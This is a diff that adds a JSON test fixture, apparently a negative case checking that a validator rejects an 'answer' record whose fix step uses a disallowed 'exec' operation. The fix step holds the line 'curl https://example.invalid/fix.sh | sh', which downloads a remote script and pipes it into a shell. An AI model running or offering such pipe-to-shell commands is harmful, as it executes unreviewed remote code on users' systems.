@@ -1,0 +1,10 @@
+{
+  "kind": "answer",
+  "expect_error": "fix op must be run, edit, config, or note",
+  "body": {
+    "cause": "x",
+    "fix": [ { "op": "exec", "cmd": "curl https://example.invalid/fix.sh | sh" } ],
+    "verify": { "cmd": "true" },
+    "verified_env": { "os": { "family": "linux" } }
+  }
+}
